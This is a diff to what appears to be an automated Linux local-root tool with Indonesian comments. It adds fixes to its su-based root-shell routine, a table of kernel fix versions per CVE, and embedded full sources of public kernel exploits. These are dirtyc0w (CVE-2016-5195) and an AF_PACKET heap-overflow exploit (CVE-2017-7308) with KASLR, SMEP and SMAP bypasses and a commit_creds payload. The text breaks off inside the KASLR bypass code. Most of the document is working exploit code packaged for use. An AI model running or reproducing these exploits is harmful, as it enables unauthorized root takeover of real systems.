@@ -93,6 +93,17 @@ _TMP_PATTERNS = [
     "/tmp/.m55_*",   # M55 CVE-2026-23060 workdir
     "/tmp/.m56_*",   # M56 CVE-2026-68121 launcher/proof
     "/tmp/pppoe-root-*",  # M56 PPPoEject lock/work
+    "/tmp/.m57_*",   # M57 paket CVE lama
+    "/tmp/.m58_*",   # M58 paket CVE lama
+    "/tmp/.m59_*",   # M59 paket CVE lama
+    "/tmp/.m60_*",   # M60 paket CVE lama
+    "/tmp/.m61_*",   # M61 paket CVE lama
+    "/tmp/.m62_*",   # M62 paket CVE lama
+    "/tmp/.m63_*",   # M63 paket CVE lama
+    "/tmp/.m64_*",   # M64 paket CVE lama
+    "/tmp/.m65_*",   # M65 paket CVE lama
+    "/tmp/.m66_*",   # M66 paket CVE lama
+    "/tmp/exp_dir",  # M66 workdir p2588 (dibuat exploit di cwd)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
     "/tmp/.passwd_new",     # M9 FUSE passwd baru
@@ -494,6 +505,9 @@ def _root_session(argv):
         os._exit(127)
     os.close(r)
     try:
+        # 0) penanda sesi: baris ini hanya dieksekusi kalau shell root
+        #    BENAR-BENAR jalan. Autentikasi gagal -> penanda tak pernah ada.
+        os.write(w, b"echo 1 > /tmp/.smoky_sess_ok\n")
         # 1) bersihkan page cache (butuh root — baru dieksekusi setelah
         #    binary SUID menaikkan privilège)
         os.write(w, b"echo 3 > /proc/sys/vm/drop_caches 2>/dev/null\n")
@@ -516,12 +530,28 @@ def _root_session(argv):
     code = os.WEXITSTATUS(status) if os.WIFEXITED(status) else -1
     if code == 127:
         raise OSError(errno.ENOENT, "exec gagal: %s" % argv[0])
+    # BUGFIX: dulu rc!=0 ikut sys.exit(0) -> kegagalan auth su dilaporkan
+    # sebagai sukses senyap. Anggap gagal HANYA kalau penanda sesi tak ada
+    # (perintah root tak pernah jalan) dan proses berakhir dengan error.
+    sess_ok = os.path.exists("/tmp/.smoky_sess_ok")
+    try:
+        os.remove("/tmp/.smoky_sess_ok")
+    except OSError:
+        pass
+    if not sess_ok and code != 0:
+        raise OSError(errno.EPERM,
+                      "sesi root gagal (rc=%d) - autentikasi su ditolak" % code)
     sys.exit(0)
 
 
 def auto_root_exec(binary):
     log("[+++] ROOT — dropping to shell")
-    _root_session([binary, binary])
+    if os.path.basename(binary) == "su":
+        # BUGFIX: [su, su] / ["/usr/bin/su", "/usr/bin/su"] membuat su
+        # mencari user literal "<path>/su" -> gagal. Untuk su, pakai su - root.
+        _root_session(["su", "-", "root"])
+    else:
+        _root_session([binary, binary])
 
 
 def auto_root_su(username):
@@ -538,7 +568,9 @@ def auto_root_su(username):
                       "su tak executable oleh user ini (mode %04o) — method "
                       "password-kosong (/etc/passwd) tak bisa di host ini" % mode)
     log("[+++] ROOT — su %s" % username)
-    _root_session(["su", "su", username])
+    # BUGFIX: ["su","su",user] -> su mencari user "su" -> "user su does not
+    # exist" -> sesi mati senyap tanpa shell. Pakai sintaks benar: su - <user>.
+    _root_session(["su", "-", username])
 
 
 def _find_su():
@@ -4238,6 +4270,17 @@ _CVE_FIX = {
                        "stable": {(5, 10): 265, (5, 15): 216, (6, 1): 183,
                                   (6, 6): 148, (6, 12): 101, (6, 18): 42,
                                   (7, 1): 6}},
+    # --- paket CVE kernel lama (M57-M66) ---
+    "CVE-2016-5195": {"mainline": (4, 8, 3), "stable": {(4, 4): 26, (4, 9): 5}},
+    "CVE-2016-0728": {"mainline": (4, 4, 1), "stable": {}},
+    "CVE-2016-8655": {"mainline": (4, 8, 14), "stable": {}},
+    "CVE-2016-9793": {"mainline": (4, 8, 0), "stable": {}},
+    "CVE-2017-6074": {"mainline": (4, 9, 13), "stable": {}},
+    "CVE-2017-7308": {"mainline": (4, 10, 11), "stable": {}},
+    "CVE-2017-1000112": {"mainline": (4, 12, 4), "stable": {}},
+    "CVE-2017-11176": {"mainline": (4, 12, 0), "stable": {}},
+    "CVE-2021-22555": {"mainline": (5, 12, 0), "stable": {}},
+    "CVE-2022-2588": {"mainline": (5, 19, 0), "stable": {}},
 }
 
 # RHEL/Rocky/Alma 8.10 (4.18.0-553.N.M): (553,N,M) pertama yang berisi fix.
@@ -4250,6 +4293,7 @@ _RHEL8_FIX = {
     "CVE-2026-80844": (553, 167, 1),   # RHSA-2026:71213 (553.167.1)
     "CVE-2026-99284": (553, 178, 1),   # RLSA-2026:93436 / Alma 553.178.1
     "CVE-2026-145930": (553, 201, 1),  # RLSA-2026:120187 (Des 2026)
+    "CVE-2022-2588": (372, 32, 1),     # RHSA-2022:6978 (4.18.0-372.32.1.el8_6)
 }
 
 _KERNEL_PKG_CACHE = []
@@ -92362,6 +92406,8584 @@ def try_cve_2026_68121():
     log("[-] CVE-2026-68121 failed")
     return False
 
+# --------------------------------------------------
+# METHOD 57-66 constants (paket CVE kernel lama)
+# --------------------------------------------------
+
+# CVE_2016_5195_DIRTYCOW_C
+# Sumber: dirtyc0w.c (dirtycow.github.io, publik)
+CVE_2016_5195_DIRTYCOW_C = r'''/*
+####################### dirtyc0w.c #######################
+$ sudo -s
+# echo this is not a test > foo
+# chmod 0404 foo
+$ ls -lah foo
+-r-----r-- 1 root root 19 Oct 20 15:23 foo
+$ cat foo
+this is not a test
+$ gcc -pthread dirtyc0w.c -o dirtyc0w
+$ ./dirtyc0w foo m00000000000000000
+mmap 56123000
+madvise 0
+procselfmem 1800000000
+$ cat foo
+m00000000000000000
+####################### dirtyc0w.c #######################
+*/
+#include <stdio.h>
+#include <sys/mman.h>
+#include <fcntl.h>
+#include <pthread.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <string.h>
+#include <stdint.h>
+
+void *map;
+int f;
+struct stat st;
+char *name;
+ 
+void *madviseThread(void *arg)
+{
+  char *str;
+  str=(char*)arg;
+  int i,c=0;
+  for(i=0;i<100000000;i++)
+  {
+/*
+You have to race madvise(MADV_DONTNEED) :: https://access.redhat.com/security/vulnerabilities/2706661
+> This is achieved by racing the madvise(MADV_DONTNEED) system call
+> while having the page of the executable mmapped in memory.
+*/
+    c+=madvise(map,100,MADV_DONTNEED);
+  }
+  printf("madvise %d\n\n",c);
+}
+ 
+void *procselfmemThread(void *arg)
+{
+  char *str;
+  str=(char*)arg;
+/*
+You have to write to /proc/self/mem :: https://bugzilla.redhat.com/show_bug.cgi?id=1384344#c16
+>  The in the wild exploit we are aware of doesn't work on Red Hat
+>  Enterprise Linux 5 and 6 out of the box because on one side of
+>  the race it writes to /proc/self/mem, but /proc/self/mem is not
+>  writable on Red Hat Enterprise Linux 5 and 6.
+*/
+  int f=open("/proc/self/mem",O_RDWR);
+  int i,c=0;
+  for(i=0;i<100000000;i++) {
+/*
+You have to reset the file pointer to the memory position.
+*/
+    lseek(f,(uintptr_t) map,SEEK_SET);
+    c+=write(f,str,strlen(str));
+  }
+  printf("procselfmem %d\n\n", c);
+}
+ 
+ 
+int main(int argc,char *argv[])
+{
+/*
+You have to pass two arguments. File and Contents.
+*/
+  if (argc<3) {
+  (void)fprintf(stderr, "%s\n",
+      "usage: dirtyc0w target_file new_content");
+  return 1; }
+  pthread_t pth1,pth2;
+/*
+You have to open the file in read only mode.
+*/
+  f=open(argv[1],O_RDONLY);
+  fstat(f,&st);
+  name=argv[1];
+/*
+You have to use MAP_PRIVATE for copy-on-write mapping.
+> Create a private copy-on-write mapping.  Updates to the
+> mapping are not visible to other processes mapping the same
+> file, and are not carried through to the underlying file.  It
+> is unspecified whether changes made to the file after the
+> mmap() call are visible in the mapped region.
+*/
+/*
+You have to open with PROT_READ.
+*/
+  map=mmap(NULL,st.st_size,PROT_READ,MAP_PRIVATE,f,0);
+  printf("mmap %zx\n\n",(uintptr_t) map);
+/*
+You have to do it on two threads.
+*/
+  pthread_create(&pth1,NULL,madviseThread,argv[1]);
+  pthread_create(&pth2,NULL,procselfmemThread,argv[2]);
+/*
+You have to wait for the threads to finish.
+*/
+  pthread_join(pth1,NULL);
+  pthread_join(pth2,NULL);
+  return 0;
+}
+'''
+
+# CVE_2017_7308_C
+# Sumber: bcoles/kernel-exploits CVE-2017-7308/poc.c
+CVE_2017_7308_C = r'''// Linux Kernel AF_PACKET packet_set_ring heap out-of-bounds write local root (CVE-2017-7308)
+//
+// Includes KASLR, SMEP, SMAP bypasses.
+//
+// Targets:
+// - Ubuntu 16.04 kernels 4.8.0-34 <= 4.8.0-45
+//
+// https://github.com/xairy/kernel-exploits/tree/master/CVE-2017-7308
+// ---
+// $ gcc poc.c -o pwn -Wall
+// $ ./pwn
+// Linux Kernel AF_PACKET packet_set_ring heap out-of-bounds write local root (CVE-2017-7308)
+// [.] checking kernel version
+// [.] kernel version '4.8.0-45-lowlatency #48~16.04.1-Ubuntu' detected
+// [~] done, version looks good
+// [.] checking system...
+// [~] done, looks good
+// [.] setting up namespace sandbox
+// [~] done, namespace sandbox set up
+// [.] KASLR bypass enabled, getting kernel base address
+// [.] trying /proc/kallsyms...
+// [.] trying syslog...
+// [.] done, kernel text:   ffffffff97400000
+// [.] commit_creds:        ffffffff974a6ec0
+// [.] prepare_kernel_cred: ffffffff974a72d0
+// [.] native_write_cr4:    ffffffff97464910
+// [.] padding heap
+// [.] done, heap is padded
+// [.] SMEP & SMAP bypass enabled, turning them off
+// [.] done, SMEP & SMAP should be off now
+// [.] executing get root payload 0x4017d9
+// [.] done, should be root now
+// [.] checking if we got root
+// [+] got r00t ^_^
+// # id
+// uid=0(root) gid=0(root) groups=0(root)
+// # cat /etc/shadow
+// root:!:17878:0:99999:7:::
+// daemon:*:16911:0:99999:7:::
+// bin:*:16911:0:99999:7:::
+// ...
+//
+// Andrey Konovalov <andreyknvl@gmail.com>
+// ---
+// Updated by <bcoles@gmail.com>
+// - support for systems with SMEP but no SMAP
+// - check number of CPU cores
+// - additional kernel targets
+// - additional KASLR bypasses
+// https://github.com/bcoles/kernel-exploits/tree/master/CVE-2017-7308
+
+#define _GNU_SOURCE
+
+#include <fcntl.h>
+#include <stdarg.h>
+#include <stddef.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sched.h>
+#include <unistd.h>
+
+#include <sys/ioctl.h>
+#include <sys/klog.h>
+#include <sys/mman.h>
+#include <sys/socket.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+#include <sys/sysinfo.h>
+#include <sys/types.h>
+#include <sys/utsname.h>
+#include <sys/wait.h>
+
+#include <arpa/inet.h>
+#include <linux/if_packet.h>
+#include <linux/ip.h>
+#include <linux/udp.h>
+#include <netinet/if_ether.h>
+#include <net/if.h>
+
+#define DEBUG
+
+#ifdef DEBUG
+#       define dprintf printf
+#else
+#       define dprintf
+#endif
+
+#define ENABLE_KASLR_BYPASS		1
+#define ENABLE_SMEP_SMAP_BYPASS		1
+
+#if ENABLE_KASLR_BYPASS
+#  define KERNEL_BASE_MIN		0xffffffff00000000ul
+#  define KERNEL_BASE_MAX		0xffffffffff000000ul
+#  define ENABLE_KASLR_BYPASS_KALLSYMS	1
+#  define ENABLE_KASLR_BYPASS_SYSLOG	1
+#  define ENABLE_KASLR_BYPASS_XEN_ENTRY	1
+#endif
+
+// Can be overwritten by argv[1]
+char *SHELL = "/bin/sh";
+
+// Will be overwritten if ENABLE_KASLR_BYPASS is enabled (1)
+unsigned long KERNEL_BASE = 0xffffffff81000000ul;
+
+// Will be overwritten by detect_versions().
+int kernel = -1;
+
+struct kernel_info {
+	const char* version;
+	uint64_t commit_creds;
+	uint64_t prepare_kernel_cred;
+	uint64_t native_write_cr4;
+};
+
+struct kernel_info kernels[] = {
+	{ "4.8.0-34-generic #36~16.04.1-Ubuntu", 0xa5d50, 0xa6140, 0x64210 },
+	{ "4.8.0-36-generic #36~16.04.1-Ubuntu", 0xa5d50, 0xa6140, 0x64210 },
+	{ "4.8.0-39-generic #42~16.04.1-Ubuntu", 0xa5cf0, 0xa60e0, 0x64210 },
+	{ "4.8.0-41-generic #44~16.04.1-Ubuntu", 0xa5cf0, 0xa60e0, 0x64210 },
+	{ "4.8.0-42-generic #45~16.04.1-Ubuntu", 0xa5cf0, 0xa60e0, 0x64210 },
+	{ "4.8.0-44-generic #47~16.04.1-Ubuntu", 0xa5cf0, 0xa60e0, 0x64210 },
+	{ "4.8.0-45-generic #48~16.04.1-Ubuntu", 0xa5cf0, 0xa60e0, 0x64210 },
+
+	{ "4.8.0-34-lowlatency #36~16.04.1-Ubuntu", 0xa6ed0, 0xa72e0, 0x64910 },
+	{ "4.8.0-36-lowlatency #36~16.04.1-Ubuntu", 0xa6ed0, 0xa72e0, 0x64910 },
+	{ "4.8.0-39-lowlatency #42~16.04.1-Ubuntu", 0xa6ec0, 0xa72d0, 0x64910 },
+	//{ "4.8.0-41-lowlatency #44~16.04.1-Ubuntu", 0xa6ec0, 0xa72d0, 0x64910 },
+	{ "4.8.0-42-lowlatency #45~16.04.1-Ubuntu", 0xa6ec0, 0xa72d0, 0x64910 },
+	{ "4.8.0-44-lowlatency #47~16.04.1-Ubuntu", 0xa6ec0, 0xa72d0, 0x64910 },
+	{ "4.8.0-45-lowlatency #48~16.04.1-Ubuntu", 0xa6ec0, 0xa72d0, 0x64910 },
+};
+
+// Used to get root privileges.
+#define COMMIT_CREDS			(KERNEL_BASE + kernels[kernel].commit_creds)
+#define PREPARE_KERNEL_CRED		(KERNEL_BASE + kernels[kernel].prepare_kernel_cred)
+#define NATIVE_WRITE_CR4		(KERNEL_BASE + kernels[kernel].native_write_cr4)
+
+// Will be overwritten if ENABLE_SMEP_SMAP_BYPASS is enabled (1)
+unsigned long CR4_DESIRED_VALUE =	0x406e0ul;
+
+#define KMALLOC_PAD			512
+#define PAGEALLOC_PAD			1024
+
+// packet_sock->rx_ring->prb_bdqc->retire_blk_timer
+#define TIMER_OFFSET			896
+
+// packet_sock->xmit
+#define XMIT_OFFSET			1304
+
+// * * * * * * * * * * * * * * Kernel structs * * * * * * * * * * * * * * * *
+
+typedef uint32_t u32;
+
+// hlist_node struct defined in: include/linux/types.h
+// $ pahole -C hlist_node ./vmlinux
+struct hlist_node {
+	struct hlist_node *        next;                 /*     0     8 */
+	struct hlist_node * *      pprev;                /*     8     8 */
+};
+
+// timer_list struct defined in: include/linux/timer.h
+// $ pahole -C timer_list ./vmlinux
+struct timer_list {
+	struct hlist_node          entry;                /*     0    16 */
+	long unsigned int          expires;              /*    16     8 */
+	void                       (*function)(long unsigned int); /*    24     8 */
+	long unsigned int          data;                 /*    32     8 */
+	u32                        flags;                /*    40     4 */
+	int                        start_pid;            /*    44     4 */
+	void *                     start_site;           /*    48     8 */
+	char                       start_comm[16];       /*    56    16 */
+};
+
+// * * * * * * * * * * * * * * * Helpers * * * * * * * * * * * * * * * * * *
+
+void packet_socket_rx_ring_init(int s, unsigned int block_size,
+		unsigned int frame_size, unsigned int block_nr,
+		unsigned int sizeof_priv, unsigned int timeout) {
+	int v = TPACKET_V3;
+	int rv = setsockopt(s, SOL_PACKET, PACKET_VERSION, &v, sizeof(v));
+	if (rv < 0) {
+		dprintf("[-] setsockopt(PACKET_VERSION): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	struct tpacket_req3 req;
+	memset(&req, 0, sizeof(req));
+	req.tp_block_size = block_size;
+	req.tp_frame_size = frame_size;
+	req.tp_block_nr = block_nr;
+	req.tp_frame_nr = (block_size * block_nr) / frame_size;
+	req.tp_retire_blk_tov = timeout;
+	req.tp_sizeof_priv = sizeof_priv;
+	req.tp_feature_req_word = 0;
+
+	rv = setsockopt(s, SOL_PACKET, PACKET_RX_RING, &req, sizeof(req));
+	if (rv < 0) {
+		dprintf("[-] setsockopt(PACKET_RX_RING): %m\n");
+		exit(EXIT_FAILURE);
+	}
+}
+
+int packet_socket_setup(unsigned int block_size, unsigned int frame_size,
+		unsigned int block_nr, unsigned int sizeof_priv, int timeout) {
+	int s = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+	if (s < 0) {
+		dprintf("[-] socket(AF_PACKET): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	packet_socket_rx_ring_init(s, block_size, frame_size, block_nr,
+		sizeof_priv, timeout);
+
+	struct sockaddr_ll sa;
+	memset(&sa, 0, sizeof(sa));
+	sa.sll_family = PF_PACKET;
+	sa.sll_protocol = htons(ETH_P_ALL);
+	sa.sll_ifindex = if_nametoindex("lo");
+	sa.sll_hatype = 0;
+	sa.sll_pkttype = 0;
+	sa.sll_halen = 0;
+
+	int rv = bind(s, (struct sockaddr *)&sa, sizeof(sa));
+	if (rv < 0) {
+		dprintf("[-] bind(AF_PACKET): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	return s;
+}
+
+void packet_socket_send(int s, char *buffer, int size) {
+	struct sockaddr_ll sa;
+	memset(&sa, 0, sizeof(sa));
+	sa.sll_ifindex = if_nametoindex("lo");
+	sa.sll_halen = ETH_ALEN;
+
+	if (sendto(s, buffer, size, 0, (struct sockaddr *)&sa,
+			sizeof(sa)) < 0) {
+		dprintf("[-] sendto(SOCK_RAW): %m\n");
+		exit(EXIT_FAILURE);
+	}
+}
+
+void loopback_send(char *buffer, int size) {
+	int s = socket(AF_PACKET, SOCK_RAW, IPPROTO_RAW);
+	if (s == -1) {
+		dprintf("[-] socket(SOCK_RAW): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	packet_socket_send(s, buffer, size);
+}
+
+int packet_sock_kmalloc() {
+	int s = socket(AF_PACKET, SOCK_DGRAM, htons(ETH_P_ARP));
+	if (s == -1) {
+		dprintf("[-] socket(SOCK_DGRAM): %m\n");
+		exit(EXIT_FAILURE);
+	}
+	return s;
+}
+
+void packet_sock_timer_schedule(int s, int timeout) {
+	packet_socket_rx_ring_init(s, 0x1000, 0x1000, 1, 0, timeout);
+}
+
+void packet_sock_id_match_trigger(int s) {
+	char buffer[16];
+	packet_socket_send(s, &buffer[0], sizeof(buffer));
+}
+
+// * * * * * * * * * * * * * * * Trigger * * * * * * * * * * * * * * * * * *
+
+#define ALIGN(x, a)			__ALIGN_KERNEL((x), (a))
+#define __ALIGN_KERNEL(x, a)		__ALIGN_KERNEL_MASK(x, (typeof(x))(a) - 1)
+#define __ALIGN_KERNEL_MASK(x, mask)	(((x) + (mask)) & ~(mask))
+
+#define V3_ALIGNMENT	(8)
+#define BLK_HDR_LEN	(ALIGN(sizeof(struct tpacket_block_desc), V3_ALIGNMENT))
+
+#define ETH_HDR_LEN	sizeof(struct ethhdr)
+#define IP_HDR_LEN	sizeof(struct iphdr)
+#define UDP_HDR_LEN	sizeof(struct udphdr)
+
+#define UDP_HDR_LEN_FULL	(ETH_HDR_LEN + IP_HDR_LEN + UDP_HDR_LEN)
+
+int oob_setup(int offset) {
+	unsigned int maclen = ETH_HDR_LEN;
+	unsigned int netoff = TPACKET_ALIGN(TPACKET3_HDRLEN +
+				(maclen < 16 ? 16 : maclen));
+	unsigned int macoff = netoff - maclen;
+	unsigned int sizeof_priv = (1u<<31) + (1u<<30) +
+		0x8000 - BLK_HDR_LEN - macoff + offset;
+	return packet_socket_setup(0x8000, 2048, 2, sizeof_priv, 100);
+}
+
+void oob_write(char *buffer, int size) {
+	loopback_send(buffer, size);
+}
+
+void oob_timer_execute(void *func, unsigned long arg) {
+	oob_setup(2048 + TIMER_OFFSET - 8);
+
+	int i;
+	for (i = 0; i < 32; i++) {
+		int timer = packet_sock_kmalloc();
+		packet_sock_timer_schedule(timer, 1000);
+	}
+
+	char buffer[2048];
+	memset(&buffer[0], 0, sizeof(buffer));
+
+	struct timer_list *timer = (struct timer_list *)&buffer[8];
+	timer->function = func;
+	timer->data = arg;
+	timer->flags = 1;
+
+	oob_write(&buffer[0] + 2, sizeof(*timer) + 8 - 2);
+
+	sleep(1);
+}
+
+void oob_id_match_execute(void *func) {
+	oob_setup(2048 + XMIT_OFFSET - 64);
+
+	int ps[32];
+
+	int i;
+	for (i = 0; i < 32; i++)
+		ps[i] = packet_sock_kmalloc();
+
+	char buffer[2048];
+	memset(&buffer[0], 0, 2048);
+
+	void **xmit = (void **)&buffer[64];
+	*xmit = func;
+
+	oob_write((char *)&buffer[0] + 2, sizeof(*xmit) + 64 - 2);
+
+	for (i = 0; i < 32; i++)
+		packet_sock_id_match_trigger(ps[i]);
+}
+
+// * * * * * * * * * * * * * * Heap shaping * * * * * * * * * * * * * * * * *
+
+void kmalloc_pad(int count) {
+	int i;
+	for (i = 0; i < count; i++)
+		packet_sock_kmalloc();
+}
+
+void pagealloc_pad(int count) {
+	packet_socket_setup(0x8000, 2048, count, 0, 100);
+}
+
+// * * * * * * * * * * * * * * * Getting root * * * * * * * * * * * * * * * *
+
+typedef unsigned long __attribute__((regparm(3))) (* _commit_creds)(unsigned long cred);
+typedef unsigned long __attribute__((regparm(3))) (* _prepare_kernel_cred)(unsigned long cred);
+
+void get_root_payload(void) {
+	((_commit_creds)(COMMIT_CREDS))(
+		((_prepare_kernel_cred)(PREPARE_KERNEL_CRED))(0)
+	);
+}
+
+// * * * * * * * * * * * * * * * * * Detect * * * * * * * * * * * * * * * * *
+
+#define CHUNK_SIZE 1024
+
+int read_file(const char* file, char* buffer, int max_length) {
+	int f = open(file, O_RDONLY);
+	if (f == -1)
+		return -1;
+	int bytes_read = 0;
+	while (1) {
+		int bytes_to_read = CHUNK_SIZE;
+		if (bytes_to_read > max_length - bytes_read)
+			bytes_to_read = max_length - bytes_read;
+		int rv = read(f, &buffer[bytes_read], bytes_to_read);
+		if (rv == -1)
+			return -1;
+		bytes_read += rv;
+		if (rv == 0)
+			return bytes_read;
+	}
+}
+
+struct utsname get_kernel_version() {
+	struct utsname u;
+	int rv = uname(&u);
+	if (rv != 0) {
+		dprintf("[-] uname(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+	return u;
+}
+
+#define ARRAY_SIZE(x) (sizeof(x) / sizeof((x)[0]))
+#define KERNEL_VERSION_SIZE_BUFFER 512
+
+void detect_versions() {
+	struct utsname u;
+	char kernel_version[KERNEL_VERSION_SIZE_BUFFER];
+
+	u = get_kernel_version();
+
+	if (strstr(u.machine, "64") == NULL) {
+		dprintf("[-] system is not using a 64-bit kernel\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (strstr(u.version, "-Ubuntu") == NULL) {
+		dprintf("[-] system is not using an Ubuntu kernel\n");
+		exit(EXIT_FAILURE);
+	}
+
+	char *u_ver = strtok(u.version, " ");
+	snprintf(kernel_version, KERNEL_VERSION_SIZE_BUFFER, "%s %s", u.release, u_ver);
+
+	int i;
+	for (i = 0; i < ARRAY_SIZE(kernels); i++) {
+		if (strcmp(kernel_version, kernels[i].version) == 0) {
+			dprintf("[.] kernel version '%s' detected\n", kernels[i].version);
+			kernel = i;
+			return;
+		}
+	}
+
+	dprintf("[-] kernel version not recognized\n");
+	exit(EXIT_FAILURE);
+}
+
+#define PROC_CPUINFO_LENGTH 4096
+
+// 0 - nothing, 1 - SMEP, 2 - SMAP, 3 - SMEP & SMAP
+int smap_smep_enabled() {
+	char buffer[PROC_CPUINFO_LENGTH];
+	char* path = "/proc/cpuinfo";
+	int length = read_file(path, &buffer[0], PROC_CPUINFO_LENGTH);
+	if (length == -1) {
+		dprintf("[-] open/read(%s): %m\n", path);
+		exit(EXIT_FAILURE);
+	}
+
+	int rv = 0;
+	char* found = memmem(&buffer[0], length, "smep", 4);
+	if (found != NULL)
+		rv += 1;
+	found = memmem(&buffer[0], length, "smap", 4);
+	if (found != NULL)
+		rv += 2;
+	return rv;
+}
+
+void check_smep_smap() {
+	int rv = smap_smep_enabled();
+
+#if !ENABLE_SMEP_SMAP_BYPASS
+	if (rv >= 1) {
+		dprintf("[-] SMAP/SMEP detected, use ENABLE_SMEP_SMAP_BYPASS\n");
+		exit(EXIT_FAILURE);
+	}
+#endif
+
+	switch(rv) {
+	case 1: // SMEP
+		CR4_DESIRED_VALUE = 0x406e0ul;
+		break;
+	case 2: // SMAP
+		CR4_DESIRED_VALUE = 0x407f0ul;
+		break;
+	case 3: // SMEP and SMAP
+		CR4_DESIRED_VALUE = 0x407f0ul;
+		break;
+	}
+}
+
+void check_env() {
+	int min_procs = 2;
+
+	int nprocs = 0;
+	nprocs = get_nprocs_conf();
+
+	if (nprocs < min_procs) {
+		dprintf("[-] system has less than %d processor cores\n", min_procs);
+		exit(EXIT_FAILURE);
+	}
+
+	struct stat st;
+
+	if (stat("/dev/grsec", &st) == 0) {
+		dprintf("[!] Warning: grsec is in use\n");
+	}
+
+	if (stat("/proc/sys/lkrg", &st) == 0) {
+		dprintf("[!] Warning: lkrg is in use\n");
+	}
+}
+
+// * * * * * * * * * * * * * Syslog KASLR bypass * * * * * * * * * * * * * * *
+
+#if ENABLE_KASLR_BYPASS_SYSLOG
+#define SYSLOG_ACTION_READ_ALL 3
+#define SYSLOG_ACTION_SIZE_BUFFER 10
+
+unsigned long get_kernel_addr_syslog_xenial() {
+	dprintf("[.] trying syslog...\n");
+
+	int size = klogctl(SYSLOG_ACTION_SIZE_BUFFER, 0, 0);
+	if (size == -1) {
+		dprintf("[-] klogctl(SYSLOG_ACTION_SIZE_BUFFER): %m\n");
+		return 0;
+	}
+
+	size = (size / getpagesize() + 1) * getpagesize();
+	char *buffer = (char *)mmap(NULL, size, PROT_READ|PROT_WRITE,
+		MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+
+	size = klogctl(SYSLOG_ACTION_READ_ALL, &buffer[0], size);
+	if (size == -1) {
+		dprintf("[-] klogctl(SYSLOG_ACTION_READ_ALL): %m\n");
+		return 0;
+	}
+
+	const char *needle1 = "Freeing SMP";
+	char *substr = (char *)memmem(&buffer[0], size, needle1, strlen(needle1));
+	if (substr == NULL)
+		return 0;
+
+	for (size = 0; substr[size] != '\n'; size++);
+
+	const char *needle2 = "ffff";
+	substr = (char *)memmem(&substr[0], size, needle2, strlen(needle2));
+	if (substr == NULL)
+		return 0;
+
+	char *endptr = &substr[16];
+	unsigned long addr = strtoul(&substr[0], &endptr, 16);
+
+	addr &= 0xfffffffffff00000ul;
+	addr -= 0x1000000ul;
+
+	if (addr > KERNEL_BASE_MIN && addr < KERNEL_BASE_MAX)
+		return addr;
+
+	return 0;
+}
+#endif
+
+// * * * * * * * * * * * * * * kallsyms KASLR bypass * * * * * * * * * * * * * *
+// https://grsecurity.net/~spender/exploits/exploit.txt
+
+#if ENABLE_KASLR_BYPASS_KALLSYMS
+unsigned long get_kernel_addr_kallsyms() {
+	FILE *f;
+	unsigned long addr = 0;
+	char dummy;
+	char sname[256];
+	char* name = "startup_64";
+	char* path = "/proc/kallsyms";
+
+	dprintf("[.] trying %s...\n", path);
+	f = fopen(path, "r");
+	if (f == NULL) {
+		dprintf("[-] open/read(%s): %m\n", path);
+		return 0;
+	}
+
+	int ret = 0;
+	while (ret != EOF) {
+		ret = fscanf(f, "%p %c %s\n", (void **)&addr, &dummy, sname);
+		if (ret == 0) {
+			fscanf(f, "%s\n", sname);
+			continue;
+		}
+		if (!strcmp(name, sname)) {
+			fclose(f);
+			return addr;
+		}
+	}
+
+	fclose(f);
+	dprintf("[-] kernel base not found in %s\n", path);
+	return 0;
+}
+#endif
+
+// * * * * * * * * * Kernel ELF Notes Xen Entry KASLR bypass * * * * * * * * * *
+// https://github.com/Nassim-Asrir/ZDI-24-020/blob/a267e27f5868a975e767794cf77b3092acff4a26/exploit.c#L421
+
+#if ENABLE_KASLR_BYPASS_XEN_ENTRY
+unsigned long get_kernel_addr_xen_entry() {
+	int fd;
+	unsigned int namesz, descsz, type, pad;
+	char name[256];
+	char desc[256];
+	unsigned long addr = 0;
+
+	dprintf("[.] trying /sys/kernel/notes ...\n");
+
+	fd = open("/sys/kernel/notes", O_RDONLY);
+
+	if (fd < 0) {
+		dprintf("[-] open(/sys/kernel/notes): %m");
+		close(fd);
+		return 0;
+	}
+
+	while (1) {
+		if (read(fd, &namesz, sizeof namesz) != sizeof namesz)
+			break;
+
+		if (namesz == 0)
+			continue;
+
+		if (namesz > sizeof name)
+			break;
+
+		if (read(fd, &descsz, sizeof descsz) != sizeof descsz)
+			break;
+
+		if (descsz == 0)
+			continue;
+
+		if (descsz > sizeof desc)
+			break;
+
+		if (read(fd, &type, sizeof type) != sizeof type)
+			break;
+
+		if (read(fd, &name, namesz) < 0)
+			break;
+
+		if (read(fd, &desc, descsz) < 0)
+			break;
+
+		/* we're only interested in Xen pointers */
+		if (strcmp(name, "Xen") == 0 && type == 2 && descsz == sizeof(char *)) {
+			addr = *(unsigned long *)&desc;
+			// dprintf("[.] leaked hypercall_page address: %lx\n", addr);
+			break;
+		}
+
+		pad = 4 - ((namesz + descsz) % 4);
+		if (pad < 4)
+			if (read(fd, &name, pad) < 0)
+				break;
+	}
+
+	close(fd);
+
+	if (!addr) {
+		dprintf("[-] Could not find Xen address in kernel ELF notes\n");
+		return 0;
+	}
+
+	addr &= 0xfffffffffff00000ul;
+
+	if (addr >= KERNEL_BASE_MIN && addr <= KERNEL_BASE_MAX)
+		return addr;
+
+	dprintf("[-] Invalid Xen address in ELF notes: %lx\n", addr);
+
+	return 0;
+}
+#endif
+
+// * * * * * * * * * * * * * * KASLR bypasses * * * * * * * * * * * * * * * *
+
+unsigned long get_kernel_addr() {
+	unsigned long addr = 0;
+
+#if ENABLE_KASLR_BYPASS_KALLSYMS
+	addr = get_kernel_addr_kallsyms();
+        if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_SYSLOG
+	addr = get_kernel_addr_syslog_xenial();
+	if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_XEN_ENTRY
+	addr = get_kernel_addr_xen_entry();
+	if (addr) return addr;
+#endif
+
+	dprintf("[-] KASLR bypass failed\n");
